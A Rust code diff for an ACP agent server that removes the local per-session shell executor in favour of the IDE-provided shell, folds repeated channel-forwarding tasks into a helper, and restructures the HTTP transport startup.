@@ -381,10 +381,8 @@ pub(crate) struct SharedAgentDeps {
     rl_warmup_updates: u32,
     rl_head: Option<zeph_skills::rl_head::RoutingHead>,
     /// Base tool composite (file/scrape/diagnostics/time + MCP + `search_code`), *not*
-    /// wrapped in any gate. Deliberately excludes `shell` (#6588) — `spawn_acp_agent` composes
-    /// a fresh per-session `ShellExecutor` (built from `shell_config`/`shell_sandbox`/etc.
-    /// below) as an outer layer around this shared chain, so each session gets its own
-    /// `RiskChainAccumulator`. `spawn_acp_agent` further composites the result with
+    /// wrapped in any gate. It has no `shell`: the only shell of an ACP session is the one the
+    /// IDE provides. `spawn_acp_agent` composites the result with
     /// `skill_loader`/`memory`/`overflow`/ACP-native fs/shell per session, then wraps the FULL
     /// per-session result in `PolicyGateExecutor -> AdversarialPolicyGateExecutor ->
     /// TrustGateExecutor` (outermost first) via `policy_gate_pieces` below and
@@ -398,25 +396,7 @@ pub(crate) struct SharedAgentDeps {
     /// Shared permission policy, threaded into `spawn_acp_agent`'s `TrustGateExecutor` wrap
     /// (via `apply_common_tool_gating`).
     permission_policy: zeph_tools::PermissionPolicy,
-    /// `config.tools.shell` snapshot (#6588), used by `spawn_acp_agent` to rebuild a fresh
-    /// `ShellExecutor` per session — see `tool_executor`'s doc comment for why shell cannot be
-    /// shared connection-wide the way the rest of the base chain is.
-    shell_config: zeph_config::tools::ShellConfig,
-    /// `[execution]` environments of every session's shell; validated at startup.
-    execution_config: zeph_config::ExecutionConfig,
-    /// `config.tools.filters` snapshot (#6588), rebuilt into a fresh `OutputFilterRegistry` per
-    /// session alongside the fresh `ShellExecutor` above.
-    shell_filters_config: zeph_config::tools::FilterConfig,
-    /// Pre-initialized OS sandbox backend + policy (#6588): initialization is real work and
-    /// connection-scoped, so it is built once here and cheaply `Arc`-cloned into each session's
-    /// fresh `ShellExecutor` rather than re-initialized per session. `None` when
-    /// `[tools.sandbox] enabled = false` or initialization failed non-strictly.
-    shell_sandbox: Option<(
-        std::sync::Arc<dyn zeph_tools::Sandbox>,
-        zeph_tools::SandboxPolicy,
-    )>,
-    /// Supervisor for the per-session `ShellExecutor`'s background shell runs (#6588). Same
-    /// `acp_mem_supervisor` instance every other connection-scoped background task in
+    /// The `acp_mem_supervisor` instance every connection-scoped background task of
     /// `build_acp_deps` uses.
     shell_task_supervisor: std::sync::Arc<zeph_common::TaskSupervisor>,
     /// Pre-built declarative-policy enforcer and adversarial-policy validator/LLM-client
@@ -707,6 +687,21 @@ pub(crate) struct PrebuiltAcpCore {
     pub(crate) supervisor: std::sync::Arc<zeph_common::TaskSupervisor>,
 }
 
+/// Re-publishes a single-consumer channel on a broadcast, so every ACP session can subscribe.
+#[cfg(feature = "acp")]
+fn forward_to_broadcast<T: Clone + Send + 'static>(
+    supervisor: &zeph_common::TaskSupervisor,
+    name: &'static str,
+    mut rx: zeph_core::instrumented_channel::InstrumentedReceiver<T>,
+    tx: tokio::sync::broadcast::Sender<T>,
+) {
+    supervisor.spawn_oneshot(std::sync::Arc::from(name), move || async move {
+        while let Some(event) = rx.recv().await {
+            let _ = tx.send(event);
+        }
+    });
+}
+
 /// Build all agent dependencies for the ACP server, from either a [`PrebuiltAcpCore`] (shared
 /// with `zeph serve-sessions`, #5420) or a fresh build from `app` when `prebuilt_core` is `None`
 /// (standalone `--acp`/`--acp-http`, unchanged behavior).
@@ -719,7 +714,6 @@ async fn build_acp_deps(
     app: &AppBuilder,
     prebuilt_core: Option<PrebuiltAcpCore>,
     prebuilt_mcp_manager: Option<std::sync::Arc<zeph_mcp::McpManager>>,
-    oauth_startup: crate::agent_setup::OAuthStartup,
 ) -> anyhow::Result<(SharedAgentDeps, Box<dyn std::any::Any>)> {
     log_acp_runtime_paths(app.config(), app.config_path());
     let embed_model = app.embedding_model();
@@ -754,27 +748,16 @@ async fn build_acp_deps(
             .overflow
             .retention_days
             .saturating_mul(86_400);
-        let cell = std::sync::Arc::new(parking_lot::Mutex::new(Some((sqlite, retention_secs))));
-        acp_mem_supervisor.spawn(zeph_common::task_supervisor::TaskDescriptor {
-            name: "overflow_cleanup",
-            restart: zeph_common::task_supervisor::RestartPolicy::RunOnce,
-            factory: move || {
-                let args = cell.lock().take();
-                async move {
-                    if let Some((sqlite, retention_secs)) = args {
-                        match sqlite.cleanup_overflow(retention_secs).await {
-                            Ok(n) if n > 0 => {
-                                tracing::info!("cleaned up {n} stale overflow entries");
-                            }
-                            Ok(_) => {}
-                            Err(e) => tracing::warn!("overflow cleanup failed: {e}"),
-                        }
-                    } else {
-                        tracing::warn!("overflow_cleanup factory called more than once");
-                    }
+        acp_mem_supervisor.spawn_oneshot(
+            std::sync::Arc::from("overflow_cleanup"),
+            move || async move {
+                match sqlite.cleanup_overflow(retention_secs).await {
+                    Ok(n) if n > 0 => tracing::info!("cleaned up {n} stale overflow entries"),
+                    Ok(_) => {}
+                    Err(e) => tracing::warn!("overflow cleanup failed: {e}"),
                 }
             },
-        });
+        );
     }
 
     let config = app.config();
@@ -805,47 +788,10 @@ async fn build_acp_deps(
 
     let permission_policy =
         zeph_tools::build_permission_policy(&config.tools, config.security.autonomy_level);
-    // #6588: `ShellExecutor` is NOT built here — unlike file/scrape/diagnostics/time/mcp (safe
-    // to share connection-wide), it must be rebuilt fresh per session in `spawn_acp_agent` so
-    // each concurrent ACP session gets its own `RiskChainAccumulator` instead of sharing one
-    // (a shared instance would let one session's turn-reset wipe another's mid-chain state, or
-    // cross-combine unrelated sessions' shell activity into a spurious chain fire). Only the
-    // expensive, connection-scoped ingredients are built once here and stored on
-    // `SharedAgentDeps` for `spawn_acp_agent` to cheaply assemble into a fresh executor per
-    // session: the OS sandbox backend (initialization is real work), the shared
-    // `ShellPolicyHandle` (so hot-reload still reaches every session's executor via
-    // `ShellExecutor::with_shared_policy`), and config snapshots for
-    // permissions/filters/task-supervisor.
-    let shell_config = config.tools.shell.clone();
-    agent_setup::new_shell_executor(&shell_config, &config.execution)?;
-    let execution_config = config.execution.clone();
-    let shell_filters_config = config.tools.filters.clone();
+    // Fails an invalid `[execution]` config like every other entry point, although the IDE
+    // `bash` does not apply these environments.
+    agent_setup::new_shell_executor(&config.tools.shell, &config.execution)?;
     let shell_policy_handle = zeph_tools::ShellPolicyHandle::new_shared(&config.tools.shell);
-    let mut shell_sandbox: Option<(
-        std::sync::Arc<dyn zeph_tools::Sandbox>,
-        zeph_tools::SandboxPolicy,
-    )> = None;
-    if config.tools.sandbox.enabled {
-        let denied_present = !config.tools.sandbox.denied_domains.is_empty();
-        match zeph_tools::sandbox::build_sandbox_with_policy(
-            config.tools.sandbox.strict,
-            config.tools.sandbox.fail_if_unavailable,
-            denied_present,
-        ) {
-            Ok(backend) => {
-                let name = backend.name();
-                let policy = crate::agent_setup::sandbox_policy_from_config(&config.tools.sandbox);
-                shell_sandbox = Some((std::sync::Arc::from(backend), policy));
-                tracing::info!(backend = name, "OS sandbox enabled (acp)");
-            }
-            Err(e) if config.tools.sandbox.strict || config.tools.sandbox.fail_if_unavailable => {
-                panic!("sandbox initialization failed: {e}");
-            }
-            Err(e) => {
-                tracing::warn!("OS sandbox unavailable, running without isolation: {e}");
-            }
-        }
-    }
     let mut scrape_executor = zeph_tools::WebScrapeExecutor::new(&config.tools.scrape)
         .with_egress_config(config.tools.egress.clone());
     let web_search_api_key = config
@@ -867,23 +813,9 @@ async fn build_acp_deps(
         if let Some(w) = web_search_executor.take() {
             web_search_executor = Some(w.with_egress_tx(egress_tx, dropped));
         }
-        {
-            let cell = std::sync::Arc::new(parking_lot::Mutex::new(Some(egress_rx)));
-            acp_mem_supervisor.spawn(zeph_common::task_supervisor::TaskDescriptor {
-                name: "egress_drain",
-                restart: zeph_common::task_supervisor::RestartPolicy::RunOnce,
-                factory: move || {
-                    let rx = cell.lock().take();
-                    async move {
-                        if let Some(rx) = rx {
-                            agent_setup::drain_egress_events(rx, None).await;
-                        } else {
-                            tracing::warn!("egress_drain factory called more than once");
-                        }
-                    }
-                },
-            });
-        }
+        acp_mem_supervisor.spawn_oneshot(std::sync::Arc::from("egress_drain"), move || {
+            agent_setup::drain_egress_events(egress_rx, None)
+        });
     }
     let mut acp_audit_logger: Option<std::sync::Arc<zeph_tools::AuditLogger>> = None;
     if config.tools.audit.enabled
@@ -908,12 +840,7 @@ async fn build_acp_deps(
     let mcp_manager = if let Some(m) = prebuilt_mcp_manager {
         m
     } else {
-        let builder =
-            crate::bootstrap::create_mcp_manager_with_vault(config, false, app.age_vault_arc());
-        let builder =
-            crate::bootstrap::wire_trust_calibration(builder, config, Some(memory.sqlite().pool()))
-                .await;
-        std::sync::Arc::new(builder)
+        acp_mcp_manager(app, Some(memory.sqlite().pool())).await
     };
     // Safe-mode gate (#6031): shared by standalone `--acp` and `serve --acp` (both call
     // `build_acp_deps`) — mirrors `agent_setup::build_tool_setup`'s runner-path gate.
@@ -929,12 +856,7 @@ async fn build_acp_deps(
         Some(&acp_mem_supervisor),
         !config.cli.safe_mode,
     ));
-    crate::agent_setup::start_mcp_oauth_connect(
-        &mcp_manager,
-        &acp_mem_supervisor,
-        config,
-        oauth_startup,
-    );
+    crate::agent_setup::start_mcp_oauth_connect(&mcp_manager, &acp_mem_supervisor, config);
     let mcp_media = if config.cli.no_mcp_media {
         tracing::info!("--no-mcp-media: MCP image passthrough disabled for this session");
         None
@@ -953,9 +875,6 @@ async fn build_acp_deps(
     // which wraps the FULLY composed tree in one outermost `TrustGateExecutor` (see
     // `apply_common_tool_gating`). Gating only this sub-tree (as before #5611) let tools
     // composed outside it (memory, MCP, skill loader) bypass Quarantine/Blocked entirely.
-    // #6588: `shell` is deliberately excluded here (see the `shell_config`/`shell_sandbox`
-    // comment above) — `spawn_acp_agent` composes a fresh per-session `ShellExecutor` as an
-    // outer layer around this shared chain instead.
     let base_executor = crate::agent_setup::build_shared_base_chain_without_shell(
         file_executor,
         scrape_executor,
@@ -1081,48 +1000,18 @@ async fn build_acp_deps(
     let (skill_reload_tx, _) = tokio::sync::broadcast::channel(broadcast_cap);
     let (config_reload_tx, _) = tokio::sync::broadcast::channel(broadcast_cap);
 
-    {
-        let skill_tx = skill_reload_tx.clone();
-        let cell = std::sync::Arc::new(parking_lot::Mutex::new(Some(mpsc_skill_rx)));
-        acp_mem_supervisor.spawn(zeph_common::task_supervisor::TaskDescriptor {
-            name: "skill_reload_fwd",
-            restart: zeph_common::task_supervisor::RestartPolicy::RunOnce,
-            factory: move || {
-                let rx = cell.lock().take();
-                let tx = skill_tx.clone();
-                async move {
-                    if let Some(mut rx) = rx {
-                        while let Some(ev) = rx.recv().await {
-                            let _ = tx.send(ev);
-                        }
-                    } else {
-                        tracing::warn!("skill_reload_fwd factory called more than once");
-                    }
-                }
-            },
-        });
-    }
-    {
-        let cfg_tx = config_reload_tx.clone();
-        let cell = std::sync::Arc::new(parking_lot::Mutex::new(Some(mpsc_config_rx)));
-        acp_mem_supervisor.spawn(zeph_common::task_supervisor::TaskDescriptor {
-            name: "config_reload_fwd",
-            restart: zeph_common::task_supervisor::RestartPolicy::RunOnce,
-            factory: move || {
-                let rx = cell.lock().take();
-                let tx = cfg_tx.clone();
-                async move {
-                    if let Some(mut rx) = rx {
-                        while let Some(ev) = rx.recv().await {
-                            let _ = tx.send(ev);
-                        }
-                    } else {
-                        tracing::warn!("config_reload_fwd factory called more than once");
-                    }
-                }
-            },
-        });
-    }
+    forward_to_broadcast(
+        &acp_mem_supervisor,
+        "skill_reload_fwd",
+        mpsc_skill_rx,
+        skill_reload_tx.clone(),
+    );
+    forward_to_broadcast(
+        &acp_mem_supervisor,
+        "config_reload_fwd",
+        mpsc_config_rx,
+        config_reload_tx.clone(),
+    );
 
     #[cfg(feature = "scheduler")]
     let (scheduler_executor, scheduler_update_tx, scheduler_custom_tx) = {
@@ -1160,48 +1049,26 @@ async fn build_acp_deps(
                 let exec = std::sync::Arc::new(result.executor);
                 let custom_rx = result.custom_rx;
                 let (ctx, _) = tokio::sync::broadcast::channel::<String>(broadcast_cap);
-                let ctx_clone = ctx.clone();
-                let cell = std::sync::Arc::new(parking_lot::Mutex::new(Some(custom_rx)));
-                acp_mem_supervisor.spawn(zeph_common::task_supervisor::TaskDescriptor {
-                    name: "sched_custom_fwd",
-                    restart: zeph_common::task_supervisor::RestartPolicy::RunOnce,
-                    factory: move || {
-                        let rx = cell.lock().take();
-                        let tx = ctx_clone.clone();
-                        async move {
-                            if let Some(mut rx) = rx {
-                                while let Some(ev) = rx.recv().await {
-                                    let _ = tx.send(ev);
-                                }
-                            } else {
-                                tracing::warn!("sched_custom_fwd factory called more than once");
-                            }
-                        }
-                    },
-                });
+                forward_to_broadcast(
+                    &acp_mem_supervisor,
+                    "sched_custom_fwd",
+                    zeph_core::instrumented_channel::InstrumentedReceiver::from_receiver(
+                        custom_rx,
+                        "sched_custom_fwd",
+                    ),
+                    ctx.clone(),
+                );
                 let update_tx = if let Some(update_rx) = result.update_rx {
                     let (utx, _) = tokio::sync::broadcast::channel::<String>(broadcast_cap);
-                    let utx_clone = utx.clone();
-                    let cell = std::sync::Arc::new(parking_lot::Mutex::new(Some(update_rx)));
-                    acp_mem_supervisor.spawn(zeph_common::task_supervisor::TaskDescriptor {
-                        name: "sched_update_fwd",
-                        restart: zeph_common::task_supervisor::RestartPolicy::RunOnce,
-                        factory: move || {
-                            let rx = cell.lock().take();
-                            let tx = utx_clone.clone();
-                            async move {
-                                if let Some(mut rx) = rx {
-                                    while let Some(ev) = rx.recv().await {
-                                        let _ = tx.send(ev);
-                                    }
-                                } else {
-                                    tracing::warn!(
-                                        "sched_update_fwd factory called more than once"
-                                    );
-                                }
-                            }
-                        },
-                    });
+                    forward_to_broadcast(
+                        &acp_mem_supervisor,
+                        "sched_update_fwd",
+                        zeph_core::instrumented_channel::InstrumentedReceiver::from_receiver(
+                            update_rx,
+                            "sched_update_fwd",
+                        ),
+                        utx.clone(),
+                    );
                     Some(utx)
                 } else {
                     None
@@ -1258,10 +1125,6 @@ async fn build_acp_deps(
         tool_executor,
         clock,
         permission_policy,
-        shell_config,
-        execution_config,
-        shell_filters_config,
-        shell_sandbox,
         shell_task_supervisor: std::sync::Arc::clone(&acp_mem_supervisor),
         policy_gate_pieces,
         capability_scopes_config,
@@ -1739,16 +1602,11 @@ async fn seed_session_mcp(
 }
 
 #[cfg(feature = "acp")]
-/// Local shell tools hidden when the IDE did not advertise `terminal` (#7202).
-const LOCAL_SHELL_TOOLS: &[&str] = &["bash"];
-
-#[cfg(feature = "acp")]
-/// Layers the IDE-proxied shell over `base`, or removes the local shell when the IDE has none.
+/// Adds the IDE-proxied shell to `base`.
 ///
-/// Fail-closed: without the `terminal` capability the local `ShellExecutor` would run commands
-/// with no IDE permission prompt (an ACP session's channel answers every confirmation with yes),
-/// so the shell tool is withheld from both the tool definitions and dispatch instead of falling
-/// back.
+/// An ACP session has no other shell (#7501): without the `terminal` capability `bash` is neither
+/// offered nor dispatched. A local shell would run with no IDE permission prompt, since an ACP
+/// session's channel answers every confirmation with yes (#7202).
 fn compose_ide_shell(
     base: std::sync::Arc<dyn ErasedToolExecutor>,
     shell: Option<zeph_acp::AcpShellExecutor>,
@@ -1758,38 +1616,8 @@ fn compose_ide_shell(
             shell,
             zeph_tools::DynExecutor(base),
         )),
-        None => std::sync::Arc::new(zeph_tools::ToolFilter::new(
-            zeph_tools::DynExecutor(base),
-            LOCAL_SHELL_TOOLS,
-        )),
+        None => base,
     }
-}
-
-/// The shell of one ACP session, built from the connection-scoped ingredients in `d`.
-#[cfg(feature = "acp")]
-fn acp_session_shell(
-    d: &SharedAgentDeps,
-    permission_policy: zeph_tools::PermissionPolicy,
-) -> zeph_tools::ShellExecutor {
-    let mut shell = agent_setup::session_shell_executor(
-        &d.shell_config,
-        &d.execution_config,
-        permission_policy,
-    )
-    .with_output_filters(if d.shell_filters_config.enabled {
-        zeph_tools::OutputFilterRegistry::default_filters(&d.shell_filters_config)
-    } else {
-        zeph_tools::OutputFilterRegistry::new(false)
-    })
-    .with_task_supervisor((*d.shell_task_supervisor).clone())
-    .with_shared_policy(&d.shell_policy_handle);
-    if let Some((ref sandbox, ref policy)) = d.shell_sandbox {
-        shell = shell.with_sandbox(std::sync::Arc::clone(sandbox), policy.clone());
-    }
-    if let Some(ref logger) = d.audit_logger {
-        shell = shell.with_audit(std::sync::Arc::clone(logger));
-    }
-    shell
 }
 
 /// Spawn an `Agent` from shared deps and per-session context, then run its loop.
@@ -1950,8 +1778,9 @@ async fn spawn_acp_agent(
 
     // Write-time memory-consent gate (issue #6490, MemGhost): the slot is created here and
     // shared with the `Agent` via `with_memory_consent_trust_slot` below.
-    let memory_consent_trust_slot: zeph_core::memory_tools::MemoryConsentTrustSlot =
-        Arc::new(parking_lot::RwLock::new(0u8));
+    let memory_consent_trust_slot: zeph_core::memory_tools::MemoryConsentTrustSlot = Arc::new(
+        parking_lot::RwLock::new(zeph_common::trust_level::TurnContextTrust::Trusted),
+    );
 
     // Build tool executor: ACP executors take priority via CompositeExecutor (first-match-wins).
     // DynExecutor wraps Arc<dyn ErasedToolExecutor> so it satisfies Agent::new's ToolExecutor bound.
@@ -1990,26 +1819,13 @@ async fn spawn_acp_agent(
     let (skill_loader_executor, skill_invoke_executor, trust_snapshot, turn_trust_floor) =
         agent_setup::build_skill_executors(&registry);
 
-    // #5958: shared trajectory risk slot/signal queue, created here (rather than further below,
-    // where they previously lived) so the same queue can be wired into this session's fresh
-    // `RiskChainAccumulator` (#6588) before the tool executor chain is composed. Written by
-    // begin_turn(), read by PolicyGateExecutor; drained by begin_turn() too.
+    // #5958: shared trajectory risk slot/signal queue. Written by begin_turn(), read by
+    // PolicyGateExecutor; drained by begin_turn() too.
     let trajectory_risk_slot: zeph_tools::TrajectoryRiskSlot =
         Arc::new(parking_lot::RwLock::new(zeph_tools::RiskLevel::Calm));
     let trajectory_signal_queue: zeph_tools::RiskSignalQueue =
         Arc::new(parking_lot::Mutex::new(Vec::new()));
 
-    // #6588: build a fresh `ShellExecutor` for THIS session instead of sharing `d.tool_executor`'s
-    // (deliberately shell-less) chain's neighbor — see `SharedAgentDeps::tool_executor`'s doc
-    // comment. Reuses the connection-scoped, expensive-to-build ingredients (sandbox, shared
-    // policy handle, permission policy, audit logger, task supervisor) so nothing here re-does
-    // real work; only the `ShellExecutor` struct itself and its `RiskChainAccumulator` (via
-    // `wire_risk_chain`, #6561/#6588) are new.
-    let (session_shell_executor, risk_chain_accumulator) = agent_setup::wire_risk_chain(
-        acp_session_shell(&d, permission_policy.clone()),
-        Arc::clone(&trajectory_signal_queue),
-        &d.shell_config,
-    );
     // Per-session MCP tool list and executor: this session's agent is the only writer of its
     // list, so a `/mcp` change or pruning in one session cannot rewrite another session's
     // executor view or provenance registry (#7075). Built-ins stay ahead of MCP tools.
@@ -2024,11 +1840,8 @@ async fn spawn_acp_agent(
         session_mcp_executor = session_mcp_executor.with_audit(Arc::clone(logger));
     }
     let tool_executor: Arc<dyn ErasedToolExecutor> = Arc::new(zeph_tools::CompositeExecutor::new(
-        session_shell_executor,
-        zeph_tools::CompositeExecutor::new(
-            zeph_tools::DynExecutor(tool_executor),
-            session_mcp_executor,
-        ),
+        zeph_tools::DynExecutor(tool_executor),
+        session_mcp_executor,
     ));
 
     // Path rules of the IDE file tools match against the session directory they use.
@@ -2102,14 +1915,10 @@ async fn spawn_acp_agent(
         &permission_policy,
         turn_trust_floor.clone(),
         mcp_ids_handle.clone(),
+        d.audit_logger.as_ref(),
         tool_directory,
     );
 
-    // #5958: shared trajectory risk slot/signal queue — written by begin_turn(), read by
-    // PolicyGateExecutor; pending risk signal queue drained by begin_turn(). Created earlier
-    // (before the per-session `ShellExecutor`/tool executor chain, for #6588) and reused here;
-    // mirrors src/runner.rs/src/daemon.rs.
-    //
     // Wire AdversarialPolicyGateExecutor / PolicyGateExecutor around the trust-gated
     // per-session composite, using the pieces pre-built once per connection in
     // `build_acp_deps` — previously these gates wrapped only the connection-scoped
@@ -2428,7 +2237,7 @@ async fn spawn_acp_agent(
     agent = agent_setup::apply_security_pipeline(
         agent,
         agent_setup::SecurityWiringInputs {
-            risk_chain_accumulator,
+            risk_chain_accumulator: None,
             mage_accumulator_config,
             typed_pages_state: d.typed_pages_state.clone(),
             trajectory_risk_slot,
@@ -2753,38 +2562,6 @@ fn collect_project_rules(skill_paths: &[PathBuf]) -> Vec<PathBuf> {
     rules
 }
 
-/// Applies pending database migrations before transports that run side by side open the database.
-///
-/// `SQLite` has no migration lock, so two first runs on a fresh database record the same version
-/// twice and one transport fails to start (#7484).
-///
-/// # Errors
-///
-/// Fails when the configuration cannot be loaded or a migration fails.
-#[cfg(feature = "acp-http")]
-pub(crate) async fn migrate_before_transports(
-    config_path: Option<&std::path::Path>,
-    vault_backend: Option<&str>,
-    vault_key: Option<&std::path::Path>,
-    vault_path: Option<&std::path::Path>,
-) -> anyhow::Result<()> {
-    let app = AppBuilder::new(
-        config_path,
-        vault_backend,
-        vault_key,
-        vault_path,
-        false,
-        false,
-    )
-    .await?;
-    let database = zeph_db::DbConfig {
-        url: crate::db_url::resolve_db_url(app.config()).to_owned(),
-        pool_size: 1,
-    };
-    database.connect().await?.close().await;
-    Ok(())
-}
-
 /// Run the ACP server over stdin/stdout.
 ///
 /// Supports multiple concurrent sessions via `SharedAgentDeps` — each `session/new` spawns
@@ -2822,17 +2599,9 @@ pub(crate) async fn run_acp_server(
             no_mcp_media,
         )
         .await?;
-        let (deps, keepalive) = Box::pin(build_acp_deps(
-            &app,
-            None,
-            None,
-            crate::agent_setup::OAuthStartup::Connect,
-        ))
-        .await?;
-        let available_models = std::sync::Arc::clone(&deps.acp_available_models);
-        let provider = deps.provider.clone();
-        zeph_acp::warm_model_caches(provider, available_models).await;
-        anyhow::Ok((app, deps, keepalive))
+        let (deps, keepalive) = Box::pin(build_acp_deps(&app, None, None)).await?;
+        warm_acp_model_caches(&deps).await;
+        anyhow::Ok((app, Arc::new(deps), keepalive))
     };
     // No session exists yet, so a shutdown during startup has nothing to save.
     let Some(started) = shutdown.run_until_cancelled(Box::pin(startup)).await else {
@@ -2840,31 +2609,54 @@ pub(crate) async fn run_acp_server(
     };
     let (_app, deps, _keepalive) = started?;
 
-    let mcp_manager = Arc::clone(&deps.mcp_manager);
-    let supervisor = Arc::clone(&deps.shell_task_supervisor);
-    let audit_logger = deps.audit_logger.clone();
     let served = Box::pin(serve_acp_stdio(
-        deps,
+        Arc::clone(&deps),
         cli_additional_dirs,
         cli_auth_methods,
         cli_message_ids,
         shutdown,
     ))
     .await;
+    release_acp(&deps.mcp_manager, Some(&deps)).await;
+    served
+}
+
+#[cfg(feature = "acp")]
+async fn warm_acp_model_caches(deps: &SharedAgentDeps) {
+    let available_models = std::sync::Arc::clone(&deps.acp_available_models);
+    zeph_acp::warm_model_caches(deps.provider.clone(), available_models).await;
+}
+
+/// Releases what an ACP process holds open. Call it once, after every transport drained.
+///
+/// `deps` is `None` when the process stopped before its dependencies were built.
+#[cfg(feature = "acp")]
+async fn release_acp(mcp_manager: &zeph_mcp::McpManager, deps: Option<&SharedAgentDeps>) {
     crate::exit::release(
-        Some(&mcp_manager),
-        Some(&supervisor),
+        Some(mcp_manager),
+        deps.map(|d| d.shell_task_supervisor.as_ref()),
         std::time::Duration::from_secs(10),
-        audit_logger.as_ref(),
+        deps.and_then(|d| d.audit_logger.as_ref()),
     )
     .await;
-    served
+}
+
+/// The MCP manager of an ACP process, with trust calibration over `pool` (#7502).
+#[cfg(feature = "acp")]
+async fn acp_mcp_manager(
+    app: &AppBuilder,
+    pool: Option<&zeph_db::DbPool>,
+) -> std::sync::Arc<zeph_mcp::McpManager> {
+    let config = app.config();
+    let manager =
+        crate::bootstrap::create_mcp_manager_with_vault(config, false, app.age_vault_arc());
+    std::sync::Arc::new(crate::bootstrap::wire_trust_calibration(manager, config, pool).await)
 }
 
 /// Serves ACP on stdin and stdout with `deps` until the input ends or `shutdown` fires.
 #[cfg(feature = "acp")]
 async fn serve_acp_stdio(
-    mut deps: SharedAgentDeps,
+    deps: std::sync::Arc<SharedAgentDeps>,
     cli_additional_dirs: Vec<std::path::PathBuf>,
     cli_auth_methods: Vec<String>,
     cli_message_ids: Option<bool>,
@@ -2889,17 +2681,16 @@ async fn serve_acp_stdio(
         resolve_auth_methods(&cli_auth_methods, deps.acp_auth_methods.clone())?;
     let effective_message_ids = cli_message_ids.unwrap_or(deps.acp_message_ids_enabled);
 
-    let mcp_manager_for_acp = Arc::clone(&deps.mcp_manager);
     let server_config = zeph_acp::AcpServerConfig {
         agent_name: deps.acp_agent_name.clone(),
         agent_version: deps.acp_agent_version.clone(),
         max_sessions: deps.acp_max_sessions,
         session_idle_timeout_secs: deps.acp_session_idle_timeout_secs,
         permission_file: deps.acp_permission_file.clone(),
-        provider_factory: deps.acp_provider_factory.take(),
+        provider_factory: deps.acp_provider_factory.clone(),
         available_models: std::sync::Arc::clone(&deps.acp_available_models),
         provider_names: deps.acp_provider_names.clone(),
-        mcp_manager: Some(mcp_manager_for_acp),
+        mcp_manager: Some(Arc::clone(&deps.mcp_manager)),
         auth_clients: deps.acp_auth_clients.clone(),
         discovery_enabled: deps.acp_discovery_enabled,
         terminal_timeout_secs: deps.acp_timeouts.terminal_secs,
@@ -2925,10 +2716,8 @@ async fn serve_acp_stdio(
         ide_mcp: deps.acp_ide_mcp.clone(),
     };
 
-    let shared = Arc::new(deps);
-
     let spawner: zeph_acp::AgentSpawner = Arc::new(move |channel, acp_ctx, session_ctx| {
-        let shared = Arc::clone(&shared);
+        let shared = Arc::clone(&deps);
         Box::pin(spawn_acp_agent(shared, channel, acp_ctx, session_ctx))
     });
 
@@ -2964,47 +2753,154 @@ fn resolve_auth_methods(
         .collect()
 }
 
-/// Run the ACP server over HTTP+SSE and WebSocket.
-///
-/// # Errors
-///
-/// Returns an error if the agent stack cannot be built or the server fails to bind.
+/// The ACP HTTP transport. Its listener is bound before the agent dependencies exist, and
+/// `GET /health` answers 503 until [`HttpTransport::start`] published them.
 #[cfg(feature = "acp-http")]
-#[expect(
-    clippy::too_many_lines,
-    clippy::too_many_arguments,
-    reason = "The ordered protocol steps share transient state and control flow, so they remain grouped without a reusable parameter type."
-)] // CLI/env passthrough for one session-bootstrap call; grouping into a struct would not reduce complexity
-pub(crate) async fn run_acp_http_server(
-    config_path: Option<&std::path::Path>,
-    vault_backend: Option<&str>,
-    vault_key: Option<&std::path::Path>,
-    vault_path: Option<&std::path::Path>,
-    bind_override: Option<&str>,
-    auth_token_override: Option<String>,
-    safe_mode: bool,
-    no_mcp_media: bool,
-    oauth_startup: crate::agent_setup::OAuthStartup,
+struct HttpTransport {
+    state: zeph_acp::AcpHttpState,
+    published: std::sync::Arc<tokio::sync::RwLock<Option<std::sync::Arc<SharedAgentDeps>>>>,
+    server: tokio::task::JoinHandle<std::io::Result<()>>,
+    drained: CancellationToken,
     shutdown: CancellationToken,
-) -> anyhow::Result<()> {
-    use std::sync::Arc;
-    use tokio::sync::RwLock;
+    mcp_manager: std::sync::Arc<zeph_mcp::McpManager>,
+}
 
-    let app = AppBuilder::new(
-        config_path,
-        vault_backend,
-        vault_key,
-        vault_path,
-        safe_mode,
-        no_mcp_media,
-    );
-    let Some(app) = shutdown.run_until_cancelled(Box::pin(app)).await else {
-        return Ok(());
-    };
-    let app = app?;
-    log_acp_runtime_paths(app.config(), app.config_path());
-    let bind_addr = bind_override.map_or_else(|| app.config().acp.http_bind.clone(), str::to_owned);
+#[cfg(feature = "acp-http")]
+impl HttpTransport {
+    async fn bind(
+        app: &AppBuilder,
+        bind_override: Option<&str>,
+        auth_token_override: Option<String>,
+        shutdown: CancellationToken,
+    ) -> anyhow::Result<Self> {
+        use std::sync::Arc;
 
+        log_acp_runtime_paths(app.config(), app.config_path());
+        let bind_addr =
+            bind_override.map_or_else(|| app.config().acp.http_bind.clone(), str::to_owned);
+        let auth_clients = http_auth_clients(app, auth_token_override).await?;
+        // Opened before the MCP manager, whose trust calibration needs the pool (#7502).
+        let store_url = crate::db_url::resolve_db_url(app.config());
+        let store = zeph_memory::store::SqliteStore::new(store_url)
+            .await
+            .inspect_err(|error| {
+                tracing::warn!(%error, "failed to open SQLite for HTTP session endpoints");
+            })
+            .ok();
+        let pool = store.as_ref().map(zeph_memory::store::SqliteStore::pool);
+        let mcp_manager = acp_mcp_manager(app, pool).await;
+        let server_config = http_server_config(
+            app,
+            auth_clients,
+            Arc::clone(&mcp_manager),
+            shutdown.clone(),
+        )
+        .await;
+
+        let published: Arc<tokio::sync::RwLock<Option<Arc<SharedAgentDeps>>>> = Arc::default();
+        let published_for_spawner = Arc::clone(&published);
+        let spawner: zeph_acp::SendAgentSpawner = Arc::new(move |channel, acp_ctx, session_ctx| {
+            let published = Arc::clone(&published_for_spawner);
+            Box::pin(async move {
+                let maybe_shared = published.read().await.clone();
+                let Some(shared) = maybe_shared else {
+                    tracing::warn!("ACP request received before runtime became ready");
+                    return;
+                };
+                Box::pin(spawn_acp_agent(shared, channel, acp_ctx, session_ctx)).await;
+            })
+        });
+        let mut state =
+            zeph_acp::AcpHttpState::new(spawner, server_config).with_shutdown(shutdown.clone());
+        if let Some(store) = store {
+            state = state.with_store(store);
+        }
+
+        let router = zeph_acp::acp_router(state.clone());
+        let listener = tokio::net::TcpListener::bind(&bind_addr).await?;
+        tracing::info!("ACP HTTP server listening on {bind_addr}");
+        let drained = CancellationToken::new();
+        let stop =
+            crate::shutdown_signal::acp_drained(state.clone(), shutdown.clone(), drained.clone());
+        let server = tokio::spawn(async move {
+            ::axum::serve(listener, router)
+                .with_graceful_shutdown(stop)
+                .await
+        }); // EXEMPT(#5144): awaited by `serve`; joinable lifecycle needed
+
